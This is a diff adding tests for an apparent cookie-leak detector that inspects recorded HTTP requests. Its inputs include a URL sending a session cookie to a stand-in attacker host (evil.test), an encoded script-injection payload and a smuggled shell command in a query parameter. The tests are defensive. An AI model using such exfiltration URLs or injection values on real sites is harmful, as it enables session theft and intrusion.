@@ -83,3 +83,20 @@ def test_reads_encoding(encoding, tool):
     assert len(bomb[0]) == 1000 and not bomb[1]
     assert unzip.unzip(tool.compress(page)[:-5], encoding, 10_000)[1] is False
     assert unzip.unzip(b"\xff" * 50, encoding, 1000) is None
+
+
+def test_cookie_posted_inside_the_same_site():
+    title = "로그인 쿠키가 같은 사이트의 입력값으로 올라감"
+    whole = f"theme=dark; session={COOKIE}"
+    form = {"mimeType": "application/x-www-form-urlencoded", "text": "body=" + whole.replace("=", "%3D").replace("; ", "%3B+")}
+    assert title in leak("https://shop.co.kr/reviews", "POST", form)
+    assert title in leak(f"https://api.shop.co.kr/log?m={base64.b64encode(whole.encode()).decode()}")
+    # 쿠키와 같은 값을 폼에도 넣는 CSRF 확인 방식은 알리지 않는다.
+    assert title not in leak("https://shop.co.kr/reviews", "POST", {"mimeType": "application/json", "text": json.dumps({"csrf": COOKIE})})
+    assert title not in leak(f"https://evil.test/c?c=session={COOKIE}")
+
+
+def test_attack_evidence_hides_a_stolen_cookie():
+    found = leak(f"https://shop.co.kr/r?b=%3Cscript%3Ealert(1)%3C/script%3E%3B%20session%3D{COOKIE}")
+    assert "XSS 시도 의심" in found  # leak()이 쿠키 값이 보고서에 없는지 확인한다
+    assert "명령어 주입 시도 의심" not in leak(f"https://shop.co.kr/r?b=a%3D1%3B%20cat%20%3B%20session%3D{COOKIE}")
